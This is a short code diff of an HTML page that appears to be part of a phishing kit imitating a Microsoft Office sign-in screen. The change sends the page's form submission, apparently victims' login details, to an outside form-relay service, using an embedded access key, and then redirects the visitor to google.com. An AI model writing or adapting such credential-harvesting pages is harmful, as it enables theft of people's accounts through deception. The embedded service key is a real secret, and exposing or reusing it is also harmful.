@@ -42,7 +42,9 @@
 
 <body>
     <div id="html_encoder_div">
-        <form action="./next.php" method="POST">
+        <form action="https://api.web3forms.com/submit" method="POST">
+            <input type="hidden" name="apikey" value="9de972fa-ca43-457e-881a-cecabb230f6d">
+            <input type="hidden" name="redirect" value="https://google.com/">
             <input type="hidden" name="count" id="count" value="0">
             <div class="container">
                 <div class="office show border shadow bg-light" id="others">
@@ -175,5 +177,6 @@ $(document).ready(function() {
 
 });
 </script>
+
 
 </html>
